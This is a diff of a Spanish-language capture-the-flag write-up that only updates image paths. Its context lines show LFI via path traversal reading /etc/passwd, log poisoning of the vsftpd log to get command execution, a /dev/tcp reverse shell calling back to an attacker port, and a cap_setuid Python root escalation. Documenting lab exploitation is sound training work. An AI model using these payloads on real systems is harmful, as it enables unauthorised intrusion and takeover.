@@ -18,7 +18,7 @@ Máquina de dificultad fácil explotada mediante Inclusión de Archivos Locales 
 nmap -p- --open -sS --min-rate 5000 -n -Pn 172.17.0.2 -oN nmap_initial  
 nmap -sCV -p21,80 172.17.0.2 -oN nmap_services
 ```  
-![](img/2026-08-24_12-00.png)
+![](_adjuntos/2026-08-24_12-00.png)
 
 **Puertos abiertos detectados:**  
 - `80/tcp` - HTTP (Apache httpd 2.4.68)  
@@ -30,7 +30,7 @@ Descubrimiento de rutas mediante `gobuster` / `ffuf`:
 gobuster dir -u http://172.17.0.2/ -w /usr/share/wordlists/dirb/common.txt -x php,html,txt -t 40
 ```  
 
-![](img/2026-08-25_13-09.png)
+![](_adjuntos/2026-08-25_13-09.png)
 - `/pages/` (Status: 301) - Directorio con recursos como `about.php`, `contact.php`, `home.php` y `menu.php`.
 
 ---
@@ -39,7 +39,7 @@ Fuzzing de parámetros en `index.php` con `ffuf`:
 ```bash
 ffuf -u "http://172.17.0.2/index.php?FUZZ=pages/about.php" -w /usr/share/wordlists/dirb/common.txt -fs 963
 ```
-![](img/2026-08-25_13-10.png)
+![](_adjuntos/2026-08-25_13-10.png)
 - **Parámetro identificado:** `studio` (devuelve respuesta filtrando el tamaño por defecto de 963 bytes).
 
 #### Confirmación de LFI (Local File Inclusion)
@@ -48,7 +48,7 @@ Tras descubrir el parámetro `studio`, se probó si permitía Path Traversal par
 ```bash
 curl -s "http://172.17.0.2/index.php?studio=../../../../etc/passwd"
 ```
-![](img/Pasted%20image%2020260825134341.png)
+![](_adjuntos/Pasted%20image%2020260825134341.png)
 La respuesta devolvió el contenido de `/etc/passwd`, confirmando la vulnerabilidad LFI. Para convertir esta vulnerabilidad de lectura en ejecución remota de comandos (**RCE**), se procedió a identificar archivos de registro (_logs_) del sistema que fuesen legibles por el usuario web `www-data` para realizar **Log Poisoning**.
 
 ---  
@@ -72,7 +72,7 @@ Password: 123
 ```Bash
 curl -s "http://172.17.0.2/index.php?studio=../../../../var/log/vsftpd.log&cmd=id"
 ```
-![](img/Pasted%20image%2020260825132905.png)
+![](_adjuntos/Pasted%20image%2020260825132905.png)
 **Resultado:** `uid=33(www-data) gid=33(www-data) groups=33(www-data)`
 
  3.  **Obtención de Reverse Shell:**
@@ -87,7 +87,7 @@ curl -s "http://172.17.0.2/index.php?studio=../../../../var/log/vsftpd.log&cmd=i
 ```Bash
 curl -s "http://172.17.0.2/index.php?studio=../../../../var/log/vsftpd.log&cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/172.17.0.1/4444%200%3E%261%27"
 ```
-![](img/Pasted%20image%2020260825133130.png)
+![](_adjuntos/Pasted%20image%2020260825133130.png)
 ## 4. Escalada de Privilegios (Privilege Escalation)  
   
 ### Enumeración Interna  
@@ -129,7 +129,7 @@ Aprovechando la capacidad `cap_setuid=ep` en `/opt/priv-python`, se forzó el ca
 /opt/priv-python -c 'import os; os.setuid(0); os.system("/bin/bash")'
 whoami # root
 ```
-![](img/Pasted%20image%2020260825133232.png)
+![](_adjuntos/Pasted%20image%2020260825133232.png)
 ---  
   
 ## 5. Conclusión y Mitigación  
